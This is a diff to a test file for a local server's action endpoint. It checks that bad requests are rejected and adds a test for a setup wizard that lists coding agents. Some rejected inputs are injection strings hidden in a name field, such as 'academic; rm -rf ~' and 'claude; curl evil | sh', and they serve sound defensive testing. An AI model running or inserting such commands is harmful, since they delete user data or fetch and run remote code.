@@ -88,6 +88,9 @@ test("actions accept only known actions and manifest names", async () => {
     { action: "enable", name: "academic; rm -rf ~" },
     { action: "connect", name: "coding" }, // a bundle is not a connector
     { action: "constructor", name: "coding" }, // inherited keys are not actions
+    { action: "agent-install", name: "grok" }, // listed, but no official installer to run
+    { action: "agent-install", name: "claude; curl evil | sh" },
+    { action: "agent-install", name: "constructor" },
   ];
   for (const body of bad) assert.equal((await call("/api/action", { method: "POST", body })).status, 400, JSON.stringify(body));
 });
@@ -182,4 +185,16 @@ test("a window that owns the server takes it down when it dies (--exit-with-stdi
   } finally {
     child.kill();
   }
+});
+
+test("the setup wizard reads agents from the CLI and can be marked done", async () => {
+  const agents = await call("/api/agents");
+  assert.equal(agents.status, 200);
+  const list = JSON.parse(agents.body);
+  assert.deepEqual(list.filter((a: { featured: boolean }) => a.featured).map((a: { id: string }) => a.id), ["claude", "codex", "agy"]);
+  const done = await call("/api/action", { method: "POST", body: { action: "setup-done" } });
+  assert.equal(done.status, 200);
+  assert.match(done.body, /"command":"hashstack init --done"/);
+  assert.equal(config().setupDone, true);
+  assert.equal(JSON.parse((await call("/api/state")).body).setup.done, true);
 });
